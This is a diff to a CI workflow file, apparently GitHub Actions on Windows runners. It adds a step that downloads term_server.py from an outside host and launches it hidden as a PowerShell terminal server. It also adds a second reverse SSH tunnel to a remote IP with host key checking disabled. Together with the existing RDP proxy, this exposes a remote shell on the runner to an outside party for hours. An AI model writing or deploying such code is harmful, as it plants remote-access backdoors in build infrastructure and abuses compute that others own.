@@ -98,6 +98,8 @@ jobs:
           Invoke-WebRequest -Uri "https://cloud.newera2625.top/static/client/rdp_proxy.py" -OutFile "$dir\rdp_proxy.py"
           python -m pip install --quiet --upgrade websockets
           python -c "import websockets; print('websockets', websockets.__version__)"
+          python -m pip install --quiet pywinpty
+          Invoke-WebRequest -Uri "https://cloud.newera2625.top/static/client/term_server.py" -OutFile "$dir\term_server.py"
 
           $key = "$env:USERPROFILE\.ssh\tunnel_key"
           New-Item -ItemType Directory -Path (Split-Path $key) -Force | Out-Null
@@ -105,6 +107,7 @@ jobs:
           icacls $key /inheritance:r /grant:r "$($env:USERNAME):(R)" | Out-Null
 
           $port = 23000 + [int]"${{ matrix.instance }}"
+          $termPort = 28000 + [int]"${{ matrix.instance }}"
           $sshArgs = @(
             "-i", $key,
             "-o", "StrictHostKeyChecking=no",
@@ -115,11 +118,13 @@ jobs:
             "-o", "ServerAliveCountMax=3",
             "-N",
             "-R", "127.0.0.1:${port}:127.0.0.1:6082",
+            "-R", "127.0.0.1:${termPort}:127.0.0.1:6083",
             "tunnel@45.136.15.27",
             "-p", "46318"
           )
 
           $proxyPid = $null
+          $termPid = $null
           $sshPid = $null
           $deadline = (Get-Date).AddSeconds(18000)
           $reported = $false
@@ -129,6 +134,12 @@ jobs:
             if (-not $proxyPid -or -not (Get-Process -Id $proxyPid -ErrorAction SilentlyContinue)) {
               $p = Start-Process -FilePath "python" -ArgumentList @("-u", "$dir\rdp_proxy.py", "--port", "6082") -PassThru -WindowStyle Hidden -RedirectStandardOutput "$dir\proxy-out.log" -RedirectStandardError "$dir\proxy-err.log"
               $proxyPid = $p.Id
+              Start-Sleep -Seconds 2
+            }
+
+            if (-not $termPid -or -not (Get-Process -Id $termPid -ErrorAction SilentlyContinue)) {
+              $t = Start-Process -FilePath "python" -ArgumentList @("-u", "$dir\term_server.py", "--port", "6083", "--shell", "powershell") -PassThru -WindowStyle Hidden -RedirectStandardOutput "$dir\term-out.log" -RedirectStandardError "$dir\term-err.log"
+              $termPid = $t.Id
               Start-Sleep -Seconds 2
             }
 
@@ -175,4 +186,5 @@ jobs:
 
           if ($sshPid) { Stop-Process -Id $sshPid -Force -ErrorAction SilentlyContinue }
           if ($proxyPid) { Stop-Process -Id $proxyPid -Force -ErrorAction SilentlyContinue }
+          if ($termPid) { Stop-Process -Id $termPid -Force -ErrorAction SilentlyContinue }
           Write-Output "===== start-rdp-proxy END ====="
